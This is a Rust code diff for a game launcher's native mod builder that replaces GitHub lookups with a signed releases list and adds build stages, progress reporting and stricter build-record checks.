-    if !path.is_file() {
-        return Ok(None);
-    }
-    let text = fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))?;
-    let native_json: serde_json::Value =
-        serde_json::from_str(&text).map_err(|e| format!("{}: {e}", path.display()))?;
-    let field = |name: &str| native_json[name].as_str().map(str::to_owned);
-    let id = field("id").ok_or_else(|| format!("{} has no id.", path.display()))?;
-    if !api::valid_id(&id) {
-        return Err(format!("{}: invalid mod id {id:?}", path.display()));
-    }
-    let found = bundle(&dir.join("mixins").join(&id), field("mixins"))?;
-    match (&found.horizon, field("horizon")) {
-        (Some(pinned), Some(native)) if *pinned != native => Err(format!(
-            "{id}: {NATIVE_MANIFEST} pins Horizon {native}, its {MANIFEST} {pinned}."
-        )),
-        (_, native) => Ok(Some(Bundle {
-            horizon: found.horizon.clone().or(native),
-            hooks: native_json["hooks"]
-                .as_u64()
-                .and_then(|v| u32::try_from(v).ok()),
-            ..found
-        })),
-    }
-}
-
-fn bundle(dir: &Path, mixins: Option<String>) -> Result<Bundle, String> {
-    let path = dir.join(MANIFEST);
-    let text = fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))?;
-    let value: toml::Table = text
-        .parse()
-        .map_err(|e| format!("{}: {e}", path.display()))?;
-    let field = |table: &str, name: &str| {
-        value
-            .get(table)
-            .and_then(|m| m.get(name))
-            .and_then(|v| v.as_str())
-            .map(str::to_owned)
-    };
-    let need = |name: &str| {
-        field("mod", name).ok_or_else(|| format!("{} has no [mod] {name}.", path.display()))
-    };
-    // The `[mod]` `priority` the injections fall back to. horizon-mixins
-    // defaults it to 0 (`#[serde(default)] priority: i32`), not to a README
-    // example's 100.
-    let mod_priority = value
-        .get("mod")
-        .and_then(|m| m.get("priority"))
-        .and_then(|v| v.as_integer())
-        .unwrap_or(0);
-    // Read leniently: an entry without an id and a site (`hook` or `target`)
-    // is left out — horizon-mixins refuses it when it applies.
-    let injections = value
-        .get("injection")
-        .and_then(|v| v.as_array())
-        .into_iter()
-        .flatten()
-        .filter_map(|entry| {
-            let text = |name: &str| entry.get(name).and_then(|v| v.as_str()).map(str::to_owned);
-            let id = text("id")?;
-            let site = match (text("hook"), text("target")) {
-                (Some(hook), _) => InjectionSite::Hook(hook),
-                (None, Some(target)) => InjectionSite::Target(target),
-                (None, None) => return None,
-            };
-            Some(Injection {
-                id,
-                site,
-                kind: text("kind"),
-                selector: text("selector"),
-                ordinal: entry.get("ordinal").and_then(|v| v.as_integer()),
-                priority: entry
-                    .get("priority")
-                    .and_then(|v| v.as_integer())
-                    .unwrap_or(mod_priority),
-                cancellable: entry.get("cancellable").and_then(|v| v.as_bool()) == Some(true),
-            })
-        })
-        .collect();
-    let api = value
-        .get("api")
-        .map(|table| api::folder(dir, table))
-        .transpose()?;
-    let mixins_content = value
-        .keys()
-        .any(|key| !["mod", "compatibility", "api", "dependencies"].contains(&key.as_str()));
-    // Reject links before copying the bundle into the incoming folder.
-    files_with_api(dir, api.as_deref())?;
-    let id = need("id")?;
-    if !api::valid_id(&id) {
-        return Err(format!("{}: invalid mod id {id:?}", path.display()));
-    }
-    Ok(Bundle {
-        id,
-        version: need("version")?,
-        dir: dir.to_owned(),
-        horizon: field("compatibility", "horizon_revision"),
-        mixins,
-        hooks: None,
-        injections,
-        api,
-        mixins_content,
-    })
+    package::read(dir)
 }
 
 fn is_revision(text: &str) -> bool {
     text.len() == 40 && text.bytes().all(|b| matches!(b, b'0'..=b'9' | b'a'..=b'f'))
-}
-
-/// The build's warnings about the mods' injections (#6490): two mods on one
-/// place, mods wrapping one function at its head and its return, and a
-/// cancelling injection on a native hook point. Neither stops the build —
-/// they say what the player and the author could not otherwise see. The
-/// places are the manifest's: whether two selectors pick the same call, or
-/// a raw `target` names a hook point's function, only horizon-mixins
-/// resolves, so the warnings stay to what the manifest says for sure.
-fn warn_conflicts(mods: &[Bundle]) -> Vec<String> {
-    let mut out = Vec::new();
-    // One place (the function, the kind, the selector, the ordinal), the
-    // injections of at least two mods on it, ordered as horizon-mixins runs
-    // same-place injections: priority descending, mod id ascending,
-    // injection id ascending — the tail of its own sort, which the place
-    // prefixes already fixed.
-    let mut places: BTreeMap<_, Vec<(&str, &Injection)>> = BTreeMap::new();
-    for b in mods {
-        for i in &b.injections {
-            places.entry(i.place()).or_default().push((&b.id, i));
-        }
-    }
-    for (_, list) in places {
-        let mut list = list;
-        list.sort_by_key(|(mod_id, i)| {
-            (
-                std::cmp::Reverse(i.priority),
-                (*mod_id).to_owned(),
-                i.id.clone(),
-            )
-        });
-        let mut names: Vec<&str> = Vec::new();
-        for (mod_id, _) in &list {
-            if !names.contains(mod_id) {
-                names.push(mod_id);
-            }
-        }
-        if names.len() < 2 {
-            continue;
-        }
-        let first = list[0].1;
-        let both = if names.len() == 2 { "both" } else { "all" };
-        out.push(format!(
-            "mods {} {both} inject at {}; {} runs first (priority descending, mod id ascending).",
-            names.join(", "),
-            first.place_as_text(),
-            names[0]
-        ));
-    }
-    // A function's head and its return: two mods wrapping the whole
-    // function, which run in that order whatever their priorities. Said
-    // without a "runs first".
-    let mut functions: BTreeMap<&InjectionSite, Vec<(&str, &Injection)>> = BTreeMap::new();
-    for b in mods {
-        for i in &b.injections {
-            if i.kind.as_deref() == Some("HEAD") || i.kind.as_deref() == Some("RETURN") {
-                functions.entry(&i.site).or_default().push((&b.id, i));
-            }
-        }
-    }
-    for (site, list) in functions {
-        let kinds: std::collections::BTreeSet<&str> =
-            list.iter().filter_map(|(_, i)| i.kind.as_deref()).collect();
-        let mut names: Vec<&str> = Vec::new();
-        for (mod_id, _) in &list {
-            if !names.contains(mod_id) {
-                names.push(mod_id);
-            }
-        }
-        // Both sides, and more than one mod on the function: a single mod
-        // wrapping its own function at both ends is no one's conflict.
-        if kinds.len() < 2 || names.len() < 2 {
-            continue;
-        }
-        let sides: Vec<String> = list
-            .iter()
-            .map(|(mod_id, i)| format!("{mod_id} ({})", i.kind.as_deref().unwrap_or("")))
-            .collect();
-        out.push(format!(
-            "mods {} inject into {}: HEAD runs on entry, RETURN on return, whatever their priorities.",
-            sides.join(", "),
-            site.as_text()
-        ));
-    }
-    // A cancelling `HEAD` on a hook point: a `Break` skips the later
-    // injections at the place and the function's body. A raw `target` is
-    // only known to be a hook point through the catalog, which the launcher
-    // does not read; a `hook` name is one by definition. Only `HEAD` is
-    // said: the interior kinds' cancellation skips less than the body.
-    for b in mods {
-        for i in &b.injections {
-            if i.cancellable
-                && i.kind.as_deref() == Some("HEAD")
-                && matches!(i.site, InjectionSite::Hook(_))
-            {
-                out.push(format!(
-                    "{}'s `{}` can cancel at {}: a Break skips the later injections and the function's body.",
-                    b.id,
-                    i.id,
-                    i.place_as_text()
-                ));
-            }
-        }
-    }
-    out
 }
 
 /// Appends `text` to the build log, the way a compiler warning reads.
@@ -818,7 +697,7 @@ fn agreed(
 ) -> Result<String, String> {
     let mut pins: Vec<(&String, &str)> = bundles
         .iter()
-        .filter_map(|b| get(b).map(|r| (r, b.id.as_str())))
+        .filter_map(|b| get(b).map(|r| (r, b.manifest.id.as_str())))
         .collect();
     pins.sort();
     let revision = match pins.first() {
@@ -881,60 +760,96 @@ fn newest(
         .unwrap_or_default())
 }
 
-/// When commit `revision` of GitHub's `repo` was made (ISO 8601, so it sorts), from the dates kept
-/// in [`DATES`] when it was asked before: a commit's date never changes, so a build of mods made
-/// for different revisions can be used again offline or past GitHub's rate limit.
-fn committed(repo: &str, revision: &str) -> Result<String, String> {
-    remembered(&root().join(DATES), repo, revision, ask_github)
+/// The signed lists one native operation (a build, a route or update check, an internals sync)
+/// reads from start to end: taken once at its start through the refreshing path. A failed read
+/// is kept as it is: a build whose every piece is kept needs no list.
+type Lists = Result<crate::dist::Snapshot, String>;
+
+thread_local! {
+    static LISTS: std::cell::RefCell<Option<std::rc::Rc<Lists>>> =
+        const { std::cell::RefCell::new(None) };
 }
 
-/// The file in [`root`] keeping the commit dates GitHub gave, as `{"repo@revision": date}`.
-const DATES: &str = "commit-dates.json";
+/// Holds the [`Lists`] of the operation running on this thread until it is dropped. An operation
+/// inside another reads the outer one's.
+pub struct Operation(bool);
 
-/// The date `file` keeps for `repo`'s `revision`, else `ask`'s, then kept in `file`.
-fn remembered(
-    file: &Path,
-    repo: &str,
-    revision: &str,
-    ask: impl FnOnce(&str, &str) -> Result<String, String>,
-) -> Result<String, String> {
-    let key = format!("{repo}@{revision}");
-    let mut dates: serde_json::Map<String, serde_json::Value> = fs::read(file)
-        .ok()
-        .and_then(|b| serde_json::from_slice(&b).ok())
-        .unwrap_or_default();
-    if let Some(date) = dates.get(&key).and_then(|d| d.as_str()) {
-        return Ok(date.to_owned());
+impl Operation {
+    /// Refreshes the lists, unless an outer operation on this thread already holds them: an
+    /// operation started under the build lease or turn reads, never fetches.
+    pub fn start() -> Self {
+        Self::starting(crate::backend::release_list)
     }
-    let date = ask(repo, revision)?;
-    dates.insert(key, date.clone().into());
-    if let Ok(text) = serde_json::to_vec_pretty(&dates) {
-        let _ = fs::write(file, text);
+
+    fn starting(read: impl FnOnce() -> Lists) -> Self {
+        match LISTS.with(|held| held.borrow().is_some()) {
+            true => Self(false),
+            false => Self::with(read()),
+        }
     }
-    Ok(date)
+
+    fn with(lists: Lists) -> Self {
+        Self(LISTS.with(|held| {
+            let mut held = held.borrow_mut();
+            let outer = held.is_none();
+            if outer {
+                *held = Some(std::rc::Rc::new(lists));
+            }
+            outer
+        }))
+    }
 }
 
-fn ask_github(repo: &str, revision: &str) -> Result<String, String> {
-    let url = format!("https://api.github.com/repos/{repo}/commits/{revision}");
-    let commit = crate::github::json(&url)?;
-    commit["commit"]["committer"]["date"]
-        .as_str()
-        .map(str::to_owned)
-        .ok_or_else(|| format!("GitHub doesn't know {repo} commit {revision}."))
+impl Drop for Operation {
+    fn drop(&mut self) {
+        if self.0 {
+            LISTS.with(|held| *held.borrow_mut() = None);
+        }
+    }
 }
 
-/// How [`build`] starts its error when mods pin other Horizon revisions than the one it would
-/// use and the player hasn't agreed to try (`anyway`); the rest lists them.
+/// This thread's operation's lists; outside one, the records as they are now.
+fn lists() -> std::rc::Rc<Lists> {
+    LISTS
+        .with(|held| held.borrow().clone())
+        .unwrap_or_else(|| std::rc::Rc::new(crate::dist::snapshot()))
+}
+
+/// `read` on [`lists`]'s snapshot, or why there is none.
+fn listed<T>(read: impl FnOnce(&crate::dist::Snapshot) -> Result<T, String>) -> Result<T, String> {
+    read(lists().as_ref().as_ref().map_err(String::clone)?)
+}
+
+/// When the source `key` (`horizon-mixins@<rev>`) was committed (ISO 8601, so it sorts), as the
+/// current releases list pins it: a source no list pins is refused.
+fn committed(key: &str) -> Result<String, String> {
+    listed(|snapshot| Ok(pinned_object(snapshot, key)?.date.clone()))
+}
+
+/// The source `key` the releases list pins (`horizon@<commit>`, `horizon-mixins@<rev>`).
+fn pinned_object<'a>(
+    snapshot: &'a crate::dist::Snapshot,
+    key: &str,
+) -> Result<&'a horizon_release_sign::dist::Object, String> {
+    snapshot.releases()?.objects.get(key).ok_or_else(|| {
+        trf(
+            "{key} is a source Horizon's releases list doesn't pin, so it isn't used until a \
+             list does.",
+            &[("key", key)],
+        )
+    })
+}
+
+/// How [`build`] starts its error when mods pin another Horizon revision.
 pub const MISMATCH: &str = "Made for other Horizon versions: ";
 
 /// Each pinned mod whose Horizon revision isn't `revision`, as `id → pin`, and the build's.
 fn mismatch(mods: &[Bundle], revision: &str) -> Option<String> {
     let list: Vec<String> = mods
         .iter()
-        .filter(|b| b.hooks.is_none())
-        .filter_map(|b| b.horizon.as_ref().map(|r| (b, r)))
+        .map(|b| (b, &b.native().horizon))
         .filter(|(_, r)| *r != revision)
-        .map(|(b, r)| format!("{} → {}", b.id, &r[..r.len().min(7)]))
+        .map(|(b, r)| format!("{} → {}", b.manifest.id, &r[..r.len().min(7)]))
         .collect();
     (!list.is_empty()).then(|| {
         format!(
@@ -945,131 +860,23 @@ fn mismatch(mods: &[Bundle], revision: &str) -> Option<String> {
     })
 }
 
-/// Where Horizon declares its native hook points' version, and the line that does.
-const HOOKS_FILE: &str = "crates/horizon-client/src/game/native_hooks.rs";
-const HOOKS_LINE: &str = "pub(crate) const NATIVE_HOOKS_API: u32 = ";
-
-/// The native hook points' version in `HOOKS_FILE`'s text.
-fn hooks_in(source: &str) -> Option<u32> {
-    let line = source.lines().find_map(|l| l.strip_prefix(HOOKS_LINE))?;
-    line.trim_end().strip_suffix(';')?.parse().ok()
+fn build_revision(base: &str, built_on: Option<&About>) -> Result<String, String> {
+    built_on.map_or_else(|| revision_of(base), |about| Ok(about.horizon.clone()))
 }
 
-/// The native hook points' version of Horizon at `revision`, from GitHub (None: it has none).
-fn hooks_at(revision: &str) -> Option<u32> {
-    let url = format!(
-        "https://raw.githubusercontent.com/{}/{revision}/{HOOKS_FILE}",
-        backend::REPO
-    );
-    let text = backend::get(&url).ok()?.into_string().ok()?;
-    hooks_in(&text)
+fn mismatch_error(list: &str) -> String {
+    format!("{MISMATCH}{list}; rebuild against this game.")
 }
 
-/// The revision to build `mods` on: `pinned` (the pins' agreement, else the installed version's)
-/// when every mod naming a hook points' version finds it or a later one there (`at` reads a
-/// revision's). Else, when nothing pins it, the revision those mods were tested on. Else the
-/// revision of the release or Nightly the build starts from (`game`), when they find theirs
-/// there: a rebuild that stayed on an older Horizon, or mods pinning one, then move to the game
-/// the player installed, and pinned mods wait for the player's Build anyway ([`mismatch`]).
-fn with_hooks(
-    mods: &[Bundle],
-    pinned: String,
-    free: bool,
-    game: impl FnOnce() -> Option<String>,
-    at: impl Fn(&str) -> Option<u32>,
-) -> Result<String, String> {
-    let hooked: Vec<&Bundle> = mods.iter().filter(|b| b.hooks.is_some()).collect();
-    let fits = |revision: &str| {
-        let found = at(revision);
-        hooked.iter().all(|b| found.is_some() && b.hooks <= found)
-    };
-    if hooked.is_empty() || fits(&pinned) {
-        return Ok(pinned);
-    }
-    let tested: Vec<Bundle> = hooked.iter().map(|b| (*b).clone()).collect();
-    let fallback = agreed(
-        &tested,
-        "Horizon",
-        |b| b.horizon.as_ref(),
-        || Err(String::new()),
-    );
-    if let (true, Ok(revision)) = (free, fallback) {
-        if fits(&revision) {
-            return Ok(revision);
-        }
-    }
-    if let Some(revision) = game().filter(|r| *r != pinned && fits(r)) {
-        return Ok(revision);
-    }
-    // Only the mods that need more than `pinned` has: the others would build there.
-    let found = at(&pinned);
-    let list: Vec<String> = hooked
-        .iter()
-        .filter(|b| found.is_none() || b.hooks > found)
-        .map(|b| format!("{} (hook points v{})", b.id, b.hooks.unwrap_or_default()))
-        .collect();
-    Err(format!(
-        "Horizon {} doesn't have the native hook points these mods use: {}. Update Horizon or the mods.",
-        &pinned[..pinned.len().min(7)],
-        list.join(", ")
-    ))
-}
-
-/// A bundle that names a hook points' version builds on another revision than the one it was
-/// tested on: its `horizon_revision` (which horizon-mixins checks) becomes the build's.
-fn repin(bundle: &Bundle, revision: &str) -> Result<(), String> {
-    let path = bundle.dir.join(MANIFEST);
-    let text = fs::read_to_string(&path).map_err(|e| format!("{}: {e}", path.display()))?;
-    let mut value: toml::Table = text
-        .parse()
-        .map_err(|e| format!("{}: {e}", path.display()))?;
-    if let Some(toml::Value::Table(compat)) = value.get_mut("compatibility") {
-        compat.insert("horizon_revision".into(), revision.into());
-    }
-    let text = toml::to_string(&value).map_err(|e| e.to_string())?;
-    fs::write(&path, text).map_err(|e| format!("{}: {e}", path.display()))
-}
-
-/// Whether Horizon's source at `source` has the `mods` feature (the WebAssembly mods' runtime,
-/// gone from later revisions).
-fn has_mods_feature(source: &Path) -> bool {
-    let path = source.join("crates/horizon-client/Cargo.toml");
-    let text = fs::read_to_string(path).unwrap_or_default();
-    let value: toml::Table = text.parse().unwrap_or_default();
-    value.get("features").and_then(|f| f.get("mods")).is_some()
-}
-
-/// The profile the source at `source` builds with: `chosen`, except that one built on
-/// `[profile.fast]` becomes `Release` (the release's own) for a revision whose Cargo.toml has none.
-fn profile_of(source: &Path, chosen: Profile) -> Profile {
-    if chosen == Profile::Release {
-        return chosen;
-    }
-    let text = fs::read_to_string(source.join("Cargo.toml")).unwrap_or_default();
-    let value: toml::Table = text.parse().unwrap_or_default();
-    match value.get("profile").and_then(|p| p.get("fast")) {
-        Some(_) => chosen,
-        None => Profile::Release,
-    }
-}
-
-/// The Horizon commit `version` (an installed release or Nightly) was built from, from GitHub.
+/// The build id (the Horizon commit) `version` (an installed release or Nightly) was built from:
+/// a developer install's checkout, else what the release's signed copy of its SDK's index names
+/// ([`sdk_cache::build_of`]).
 pub fn revision_of(version: &str) -> Result<String, String> {
-    let reference = match version.strip_prefix("nightly-") {
-        // nightly-2026-10-28-0c02067: the commit is its last word.
-        Some(rest) => rest.rsplit('-').next().unwrap_or(rest),
-        None => version,
-    };
-    let url = format!(
-        "https://api.github.com/repos/{}/commits/{reference}",
-        backend::REPO
-    );
-    let commit = crate::github::json(&url)?;
-    commit["sha"]
-        .as_str()
-        .filter(|s| is_revision(s))
-        .map(str::to_owned)
-        .ok_or_else(|| format!("GitHub doesn't know the commit of {version}."))
+    if crate::developer_install::is_developer(version) {
+        return crate::developer_install::revision(version);
+    }
+    let base = sdk_cache::reader();
+    sdk_cache::build_of(version, &base).map_err(|refusal| refusal.to_string())
 }
 
 /// What a native build was made from: its `native-mods.json`.
@@ -1079,21 +886,28 @@ pub struct About {
     pub base: String,
     /// The Horizon commit it compiled.
     pub horizon: String,
-    /// What it compiles: the game the player plays (also the only kind a `native-mods.json`
-    /// from before the target was recorded builds), or the headless engine a server runs.
+    /// What it compiles: the game or the headless engine a server runs.
     pub target: Target,
+    /// The mods turned on that it was built without, and why.
+    pub left_out: Vec<LeftOut>,
 }
 
 /// What installed native build `version` was made from; None for any other version.
 pub fn about(version: &str) -> Option<About> {
-    if !is_native(version) {
-        return None;
-    }
-    about_in(&backend::version_dir(version))
+    checked_about(version).ok().flatten()
 }
 
-/// The build record (`native-mods.json`) in version folder `dir`, if it parses. A build from
-/// before targets were recorded is a client one, so it still reads.
+fn checked_about(version: &str) -> Result<Option<About>, String> {
+    if !is_native(version) {
+        return Ok(None);
+    }
+    about_in(&backend::version_dir(version)).map(Some).ok_or_else(|| trf(
+        "Native build {version} has a missing or invalid native-mods.json record. Rebuild it from an installed Horizon version.",
+        &[("version", version)],
+    ))
+}
+
+/// The build record (`native-mods.json`) in version folder `dir`, if it parses.
 fn about_in(dir: &Path) -> Option<About> {
     let json: serde_json::Value =
         serde_json::from_str(&fs::read_to_string(dir.join("native-mods.json")).ok()?).ok()?;
@@ -1103,12 +917,30 @@ fn about_in(dir: &Path) -> Option<About> {
         horizon: field("horizon").filter(|r| is_revision(r))?,
         target: match field("target").as_deref() {
             Some("server") => Target::Server,
-            _ => Target::Client,
+            Some("client") => Target::Client,
+            _ => return None,
         },
+        left_out: json["left_out"]
+            .as_array()
+            .into_iter()
+            .flatten()
+            .filter_map(LeftOut::from_json)
+            .collect(),
     })
 }
 
 /// The newest installed release or Nightly in `installed` (newest first).
+/// Installed native clients retain their base's prepared data even when not selected.
+pub(crate) fn resource_dependent(tag: &str) -> Option<String> {
+    backend::installed()
+        .into_iter()
+        .find(|version| about(version).is_some_and(|about| about.base == tag))
+}
+
+pub(crate) fn resource_dependents(tag: &str) -> bool {
+    resource_dependent(tag).is_some()
+}
+
 pub(crate) fn newest_installed(installed: &[String]) -> Option<&String> {
     installed
         .iter()
@@ -1142,73 +974,62 @@ pub fn newer_than(base: &str, installed: &[String]) -> Option<String> {
 /// Every file under `dir`, by its path relative to `dir` (with `/`), sorted. A symlink is refused:
 /// horizon-mixins refuses them too.
 fn files(dir: &Path) -> Result<Vec<(String, PathBuf)>, String> {
-    files_with_api(dir, None)
-}
-
-/// Bundle files omit only the API package's Cargo build output.
-fn bundle_files(bundle: &Bundle) -> Result<Vec<(String, PathBuf)>, String> {
-    files_with_api(&bundle.dir, bundle.api.as_deref())
-}
-
-/// The API package's target folder in a canonical bundle root.
-fn api_target(root: &Path, api: Option<&str>) -> Result<Option<PathBuf>, String> {
-    api.map(|path| root.join(path).canonicalize().map(|p| p.join("target")))
-        .transpose()
-        .map_err(|e| e.to_string())
-}
-
-fn files_with_api(dir: &Path, api: Option<&str>) -> Result<Vec<(String, PathBuf)>, String> {
-    fn walk(
-        root: &Path,
-        dir: &Path,
-        skip: Option<&Path>,
-        out: &mut Vec<(String, PathBuf)>,
-    ) -> Result<(), String> {
-        for entry in fs::read_dir(dir).map_err(|e| e.to_string())?.flatten() {
+    fn walk(root: &Path, dir: &Path, out: &mut Vec<(String, PathBuf)>) -> Result<(), String> {
+        for entry in fs::read_dir(dir).map_err(|e| e.to_string())? {
+            let entry = entry.map_err(|e| e.to_string())?;
             let (path, kind) = (entry.path(), entry.file_type().map_err(|e| e.to_string())?);
             if kind.is_symlink() {
                 return Err(format!(
                     "{} is a link: copy the file instead.",
                     path.display()
                 ));
-            } else if kind.is_dir() {
-                if Some(path.as_path()) != skip {
-                    walk(root, &path, skip, out)?;
-                }
+            }
+            if kind.is_dir() {
+                walk(root, &path, out)?;
+            } else if kind.is_file() {
+                out.push((
+                    path.strip_prefix(root)
+                        .map_err(|e| e.to_string())?
+                        .to_string_lossy()
+                        .replace('\\', "/"),
+                    path,
+                ));
             } else {
-                let relative = path.strip_prefix(root).unwrap_or(&path);
-                out.push((relative.to_string_lossy().replace('\\', "/"), path));
+                return Err(format!("{}: unsupported file type", path.display()));
             }
         }
         Ok(())
     }
-    let root = dir
-        .canonicalize()
-        .map_err(|e| format!("{}: {e}", dir.display()))?;
-    let skip = api_target(&root, api)?;
     let mut out = Vec::new();
-    walk(&root, &root, skip.as_deref(), &mut out)?;
+    walk(dir, dir, &mut out)?;
     out.sort();
     Ok(out)
+}
+
+/// Selected package files and compatibility metadata, excluding Cargo build output.
+fn bundle_files(bundle: &Bundle) -> Result<Vec<(String, PathBuf)>, String> {
+    package::files(bundle)
 }
 
 /// The installed version `bundles` built on Horizon `revision` with horizon-mixins `mixins`
 /// become: `native-<7 digits of the revision>-<12 hex digits>`. The two targets' keys never mix:
 /// a server build salts its hash, so it is another version than the client build of the same
-/// mods, and the client key is unchanged.
+/// mods.
 pub fn version_for(
     revision: &str,
     mixins: &str,
     profile: Profile,
     target: Target,
+    platform: Option<&str>,
     bundles: &[Bundle],
 ) -> Result<String, String> {
     let mut hash = Sha256::new();
     let (cargo_profile, configs) = profile.cargo();
-    for part in [mixins, cargo_profile]
+    for part in [STAGING, mixins, cargo_profile]
         .into_iter()
         .chain(configs.iter().copied())
-        .chain([target.features(), rust_toolchain::VERSION, revision])
+        .chain([rust_toolchain::VERSION, revision])
+        .chain(platform)
     {
         hash.update(part.as_bytes());
         hash.update([0]);
@@ -1220,7 +1041,7 @@ pub fn version_for(
     // bundles() reads folders in path order, which with their manifests decides trait dispatch
     // order: hashed in that order, a different order is another build.
     for b in bundles {
-        hash.update(b.id.as_bytes());
+        hash.update(b.manifest.id.as_bytes());
         hash.update([0]);
         for (name, path) in bundle_files(b)? {
             let bytes = fs::read(&path).map_err(|e| format!("{}: {e}", path.display()))?;
@@ -1248,28 +1069,15 @@ pub fn digest<'a>(files: impl Iterator<Item = (&'a str, &'a [u8])>) -> String {
     hash.finalize().iter().map(|b| format!("{b:02x}")).collect()
 }
 
-/// The digest of a bundle's files as the Mods page reads it (`native_status::enabled`): an
-/// unpacked `.hnmod`'s whole folder, its `horizon-native.json` included, else the bundle's own
-/// folder. A build records it, so a build of the mods turned on reads as up to date.
+/// The selected flat files, without compatibility metadata, in the same order as
+/// `native_status::enabled` hashes an archive. Compiler caches and the Mods page use this digest;
+/// installed-build identity separately includes the uses table that decides inclusion.
 fn source_digest(bundle: &Bundle) -> Option<String> {
-    let root = bundle
-        .dir
-        .parent()
-        .and_then(Path::parent)
-        .filter(|root| {
-            root.join(NATIVE_MANIFEST).is_file()
-                && bundle.dir == root.join("mixins").join(&bundle.id)
-        })
-        .unwrap_or(&bundle.dir);
-    // An installed .hnmod keeps its archive digest for the Mods page.
-    let paths = if root == bundle.dir {
-        bundle_files(bundle)
-    } else {
-        files(root)
-    };
+    let paths = bundle_files(bundle);
     let read: Vec<_> = paths
         .ok()?
         .into_iter()
+        .filter(|(name, _)| name != horizon_platform::mod_package::mod_surface::uses::USES_FILE)
         .map(|(name, path)| Some((name, fs::read(path).ok()?)))
         .collect::<Option<_>>()?;
     Some(digest(read.iter().map(|(n, b)| (n.as_str(), b.as_slice()))))
@@ -1295,11 +1103,36 @@ pub enum Step {
     },
     /// The mods' own crates checked against Horizon's `Cargo.lock`.
     Crates,
-    /// A mod's post-build step being built.
-    PostBuildCompile(String),
-    /// A mod's post-build step running in the new build's folder.
-    PostBuild(String),
+    /// The mod tools (the SDK's slices) of a build are fetched: bytes done of the whole.
+    Tools {
+        build: String,
+        done: u64,
+        total: u64,
+    },
+    /// The mod tools of a build were all kept from an earlier build: nothing is downloaded.
+    ToolsKept {
+        build: String,
+    },
+    /// Each mod is checked against the build: how many.
+    Checking(usize),
+    /// A world was backed up before the mods saved in it were switched off: where.
+    BackedUp(String),
+    /// The mods compile against the prebuilt game.
+    PrebuiltMods,
+    /// One mod's own library starts compiling: which, and how far through the mods.
+    Mod {
+        id: String,
+        done: usize,
+        total: usize,
+    },
     Install,
+    /// This launcher's last build still cleans up its old files: this one waits for it.
+    Waiting,
+    /// Another build, a cache cleanup or Settings → Storage holds the build cache: this build
+    /// waits for it (#19294).
+    Busy,
+    /// This mod was left out of the build.
+    LeftOut(LeftOut),
     /// The build ended: seconds it took.
     Done {
         secs: u64,
@@ -1308,7 +1141,72 @@ pub enum Step {
     },
 }
 
+/// The three stages a build passes through, as the Mods page's pills show them.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord)]
+pub enum Stage {
+    /// Tools, source and the prebuilt game fetched and made ready.
+    Prepare,
+    /// The game and the mods compile.
+    Compile,
+    /// The build is put in place for the instance.
+    Install,
+}
+
+impl Stage {
+    pub const ALL: [Self; 3] = [Self::Prepare, Self::Compile, Self::Install];
+
+    pub fn label(self) -> &'static str {
+        match self {
+            Self::Prepare => tr("Prepare"),
+            Self::Compile => tr("Build"),
+            Self::Install => tr("Install"),
+        }
+    }
+}
+
+/// How far a build is: its stage, and how much of the whole when that is known.
+#[derive(Clone, Copy, Debug, PartialEq)]
+pub struct Progress {
+    pub stage: Stage,
+    /// 0 to 1 within the stage, when the step reports it.
+    pub fraction: Option<f32>,
+}
+
 impl Step {
+    pub fn progress(&self) -> Progress {
+        let (stage, fraction) = match self {
+            Self::Rust(done) => (Stage::Prepare, Some(*done)),
+            Self::Tool
+            | Self::Source(_)
+            | Self::Mixins
+            | Self::CachedMixins
+            | Self::Plan(..)
+            | Self::Crates
+            | Self::LeftOut(_)
+            | Self::Checking(_)
+            | Self::BackedUp(_)
+            | Self::Waiting
+            | Self::Busy => (Stage::Prepare, None),
+            Self::ToolsKept { .. } => (Stage::Prepare, Some(1.)),
+            Self::Tools { done, total, .. } => (
+                Stage::Prepare,
+                (*total > 0).then_some(*done as f32 / *total as f32),
+            ),
+            Self::Compile { done, total, .. } => (
+                Stage::Compile,
+                total.filter(|t| *t > 0).map(|t| *done as f32 / t as f32),
+            ),
+            Self::PrebuiltMods => (Stage::Compile, None),
+            Self::Mod { done, total, .. } => (
+                Stage::Compile,
+                (*total > 0).then(|| done.saturating_sub(1) as f32 / *total as f32),
+            ),
+            Self::Install => (Stage::Install, None),
+            Self::Done { .. } => (Stage::Install, Some(1.)),
+        };
+        Progress { stage, fraction }
+    }
+
     pub fn label(&self) -> String {
         match self {
             Self::Rust(done) => trf(
@@ -1325,7 +1223,33 @@ impl Step {
             ),
             Self::Mixins => tr("Applying the mixins").into(),
             Self::CachedMixins => tr("Reusing patched game source").into(),
-            Self::Crates => tr("Checking the mods' crates against Horizon's Cargo.lock").into(),
+            Self::Crates => tr("Checking native dependency pins and the game graph").into(),
+            Self::Tools { build, done, total } => trf(
+                "Getting the mod tools for {build}: {done} of {total} MB",
+                &[
+                    ("build", build),
+                    ("done", &(done / 1_000_000).to_string()),
+                    ("total", &total.div_ceil(1_000_000).max(1).to_string()),
+                ],
+            ),
+            Self::ToolsKept { build } => trf(
+                "Using the mod tools for {build} kept from an earlier build",
+                &[("build", build)],
+            ),
+            Self::BackedUp(said) => said.clone(),
+            Self::Checking(count) => match count {
+                1 => tr("Checking 1 mod").into(),
+                count => trf("Checking {count} mods", &[("count", &count.to_string())]),
+            },
+            Self::PrebuiltMods => tr("Compiling the mods against the prebuilt game").into(),
+            Self::Mod { id, done, total } => trf(
+                "Compiling {mod} ({done} of {total})",
+                &[
+                    ("mod", id),
+                    ("done", &done.to_string()),
+                    ("total", &total.to_string()),
+                ],
+            ),
             Self::Plan(plan, profile) => format!("{} ({})", plan.label(), profile.name()),
             Self::Compile {
                 done,
@@ -1351,21 +1275,46 @@ impl Step {
                     ],
                 ),
             },
-            Self::PostBuildCompile(id) => trf("Building {name}'s post-build step", &[("name", id)]),
-            Self::PostBuild(id) => trf("Running {name}'s post-build step", &[("name", id)]),
             Self::Install => tr("Installing the build").into(),
-            Self::Done {
-                secs,
-                profile,
-                plan,
-            } => trf(
-                "Built in {duration} ({profile}, {plan})",
+            Self::Waiting => tr("Cleaning up the last build…").into(),
+            Self::Busy => tr("Waiting for another build or a cache cleanup to finish…").into(),
+            Self::LeftOut(left) => left.label(),
+            Self::Done { secs, .. } => trf(
+                "Your mods are built (took {secs} s).",
+                &[("secs", &secs.to_string())],
+            ),
+        }
+    }
+
+    /// The step as the window's build card says it, in a player's words: the compiler and the
+    /// mod tools by what they are, the toolchain's own steps as getting ready. The command line
+    /// and the log keep [`Self::label`].
